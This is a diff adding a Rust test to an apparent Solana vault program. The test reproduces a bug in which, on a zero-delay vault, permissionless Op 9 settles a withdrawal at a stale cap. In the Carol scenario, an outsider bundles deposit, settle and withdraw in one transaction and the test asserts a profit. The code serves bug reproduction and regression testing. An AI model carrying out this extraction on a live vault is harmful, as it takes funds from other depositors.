@@ -22268,4 +22268,149 @@ mod tests {
         assert!(find_leg(&e, victim.pfl, mb).1 > 0, "Issue #338: healthy MB hedge must remain intact");
         e.check("boring-103-issue338-post");
     }
+
+    #[test]
+    fn boring_op9_delay0_stale_cap() {
+        let elf = load_elf("percolator.so");
+        let pv_elf = load_elf("percolator_vault.so");
+
+        // Run one scenario on an isolated flat vault (lockupSlots = 0, withdrawDelaySlots = `delay`):
+        // Alice ($10k) + Bob ($10k), Alice queues 8,000 shares via Op 5 (exitCap = $8k),
+        // vault realized NAV rises +50% (+$10k -> $30k, so Alice's 8,000 shares are worth $12k live).
+        // mode 0: Alice withdraws via Op 3;
+        // mode 1: permissionless keeper settles via Op 9;
+        // mode 2 (delay == 0): outsider Carol bundles [Op 2 Deposit($1M), Op 9 Settle(Alice), Op 3 Withdraw(all)] in 1 tx.
+        let run = |delay: u64, mode: u8| -> (u64, u64, u64, i128) {
+            let mut e = BoringEnv::new(&elf);
+            let pv_prog = Address::new_unique();
+            e.svm.add_program(pv_prog, &pv_elf).unwrap();
+
+            let alice = Keypair::new();
+            let bob = Keypair::new();
+            let keeper = Keypair::new();
+            let carol = Keypair::new();
+            for kp in [&alice, &bob, &keeper, &carol] {
+                e.svm.airdrop(&kp.pubkey(), 1_000_000_000).unwrap();
+            }
+
+            let pv_vault_kp = create_prog_acc_kp(&mut e.svm, &pv_prog, PV_SIZE);
+            let pv_vault = pv_vault_kp.pubkey();
+            let (pv_pda, pv_bump) = Address::find_program_address(&[b"pvlt", pv_vault.as_ref()], &pv_prog);
+            let pv_pfl = create_prog_acc(&mut e.svm, &e.prog_id, PFL_SIZE);
+            let pv_fee_tok = create_tok_acc(&mut e.svm, &e.mint, &pv_pda, 0);
+
+            let alice_tok = create_tok_acc(&mut e.svm, &e.mint, &alice.pubkey(), 10_000 * POS_SCALE);
+            let bob_tok = create_tok_acc(&mut e.svm, &e.mint, &bob.pubkey(), 10_000 * POS_SCALE);
+            let alice_rec_kp = create_prog_acc_kp(&mut e.svm, &pv_prog, PV_REC_SIZE);
+            let bob_rec_kp = create_prog_acc_kp(&mut e.svm, &pv_prog, PV_REC_SIZE);
+            let (alice_rec, bob_rec) = (alice_rec_kp.pubkey(), bob_rec_kp.pubkey());
+
+            let mut init = ix_init_pv_vault(
+                pv_prog, pv_vault, e.payer.pubkey(), e.dex, pv_pfl, pv_pda, pv_fee_tok,
+                e.prog_id, pv_prog, pv_bump, 0, 0, POS_SCALE, &[1],
+            );
+            init.data.extend_from_slice(&delay.to_le_bytes());
+            send_ok(&mut e.svm, init, &e.payer, &[&e.payer, &pv_vault_kp]);
+
+            send_ok(&mut e.svm, with_fresh_pv_receipt(ix_deposit_pv_mkts(
+                pv_prog, pv_vault, alice_rec, alice.pubkey(), alice_tok,
+                e.dex, pv_pfl, e.mint, e.dex_vault, TOKEN_PROGRAM_ID, e.prog_id,
+                10_000 * POS_SCALE, &[],
+            )), &e.payer, &[&e.payer, &alice, &alice_rec_kp]);
+            send_ok(&mut e.svm, with_fresh_pv_receipt(ix_deposit_pv_mkts(
+                pv_prog, pv_vault, bob_rec, bob.pubkey(), bob_tok,
+                e.dex, pv_pfl, e.mint, e.dex_vault, TOKEN_PROGRAM_ID, e.prog_id,
+                10_000 * POS_SCALE, &[],
+            )), &e.payer, &[&e.payer, &bob, &bob_rec_kp]);
+
+            let alice_req = 8_000 * POS_SCALE;
+            send_ok(&mut e.svm, ix_request_withdraw_pv(
+                pv_prog, pv_vault, alice_rec, alice.pubkey(), pv_pfl, e.prog_id, alice_req, &[],
+            ), &e.payer, &[&e.payer, &alice]);
+            let unlock = read_u64(&e.svm, &alice_rec, PVR_WITHDRAW_UNLOCK_SLOT);
+            assert_eq!(unlock, e.slot + delay);
+            if delay > 0 {
+                e.advance_slot(delay + 1);
+            }
+
+            // Realized NAV rises +50% (+$10,000 -> $30,000 total equity on 20,000 shares).
+            let gain = 10_000 * POS_SCALE;
+            let donor_tok = create_tok_acc(&mut e.svm, &e.mint, &keeper.pubkey(), gain);
+            send_ok(&mut e.svm, ix_deposit_collateral(
+                e.prog_id, e.dex, pv_pfl, keeper.pubkey(), donor_tok,
+                e.mint, e.dex_vault, TOKEN_PROGRAM_ID, gain,
+            ), &keeper, &[&keeper]);
+
+            let exit_cap = read_u64(&e.svm, &alice_rec, PVR_EXIT_CAP_PAYOUT);
+            let cap = read_u64(&e.svm, &pv_pfl, 88);
+            let tot_sh = read_u64(&e.svm, &pv_vault, PV_TOTAL_SHARES);
+            let live = ((alice_req as u128) * (cap as u128) / (tot_sh as u128)) as u64;
+            let a0 = token_amount(&e.svm, &alice_tok);
+
+            let mut op9_ix = ix_withdraw_pv_mkts(
+                pv_prog, pv_vault, alice_rec, alice.pubkey(), alice_tok,
+                e.dex, pv_pfl, pv_pda, e.mint, e.dex_vault, TOKEN_PROGRAM_ID, e.prog_id, 0, &[],
+            );
+            op9_ix.accounts[2].is_signer = false;
+            op9_ix.data = vec![9];
+
+            let mut carol_net: i128 = 0;
+            match mode {
+                0 => {
+                    let op3_ix = ix_withdraw_pv_mkts(
+                        pv_prog, pv_vault, alice_rec, alice.pubkey(), alice_tok,
+                        e.dex, pv_pfl, pv_pda, e.mint, e.dex_vault, TOKEN_PROGRAM_ID, e.prog_id, alice_req, &[],
+                    );
+                    send_ok(&mut e.svm, op3_ix, &e.payer, &[&e.payer, &alice]);
+                }
+                1 => {
+                    send_ok(&mut e.svm, op9_ix, &keeper, &[&keeper]);
+                }
+                2 => {
+                    let carol_dep = 1_000_000 * POS_SCALE;
+                    let carol_tok = create_tok_acc(&mut e.svm, &e.mint, &carol.pubkey(), carol_dep);
+                    let carol_rec_kp = create_prog_acc_kp(&mut e.svm, &pv_prog, PV_REC_SIZE);
+                    let carol_rec = carol_rec_kp.pubkey();
+                    let carol_sh = ((carol_dep as u128) * (tot_sh as u128) / (cap as u128)) as u64;
+                    let ix_dep = with_fresh_pv_receipt(ix_deposit_pv_mkts(
+                        pv_prog, pv_vault, carol_rec, carol.pubkey(), carol_tok,
+                        e.dex, pv_pfl, e.mint, e.dex_vault, TOKEN_PROGRAM_ID, e.prog_id, carol_dep, &[],
+                    ));
+                    let ix_wd = ix_withdraw_pv_mkts(
+                        pv_prog, pv_vault, carol_rec, carol.pubkey(), carol_tok,
+                        e.dex, pv_pfl, pv_pda, e.mint, e.dex_vault, TOKEN_PROGRAM_ID, e.prog_id, carol_sh, &[],
+                    );
+                    send_ixs_ok(&mut e.svm, &[ix_dep, op9_ix, ix_wd], &carol, &[&carol, &carol_rec_kp]);
+                    carol_net = token_amount(&e.svm, &carol_tok) as i128 - carol_dep as i128;
+                }
+                _ => unreachable!(),
+            }
+            let alice_paid = token_amount(&e.svm, &alice_tok) - a0;
+            (alice_paid, exit_cap, live, carol_net)
+        };
+
+        let (op3_d40, cap_d40, live_d40, _) = run(40, 0);
+        let (op9_d40, _, _, _) = run(40, 1);
+        let (op3_d0, cap_d0, live_d0, _) = run(0, 0);
+        let (op9_d0, _, _, _) = run(0, 1);
+        let (alice_sand, _, _, carol_net) = run(0, 2);
+
+        println!(
+            "[repro-op9-delay0] delay=40: op3={} op9={} cap={} live={}\n\
+             [repro-op9-delay0] delay=0:  op3={} op9={} cap={} live={} shortfall={} carol_1tx_net={} (alice_sandwich={})",
+            op3_d40, op9_d40, cap_d40, live_d40,
+            op3_d0, op9_d0, cap_d0, live_d0, op3_d0.saturating_sub(op9_d0), carol_net, alice_sand
+        );
+
+        // Control (withdrawDelaySlots = 40): Op 3 and Op 9 both pay exitCapPayout.
+        assert_eq!(op3_d40, cap_d40);
+        assert_eq!(op9_d40, op3_d40);
+        // Bug on delay = 0: Op 3 pays live, while Op 9 pays the stale request-time cap,
+        // allowing a 1-tx [Op 2 deposit, Op 9 settle, Op 3 withdraw] atomic extraction.
+        assert_eq!(op3_d0, live_d0);
+        assert_eq!(op9_d0, cap_d0);
+        assert!(op9_d0 < op3_d0, "expected Op 9 ({op9_d0}) < Op 3 ({op3_d0}) on delay-0 vault");
+        assert_eq!(alice_sand, cap_d0);
+        assert!(carol_net > 0, "expected positive 1-tx extraction profit, got {carol_net}");
+    }
 }
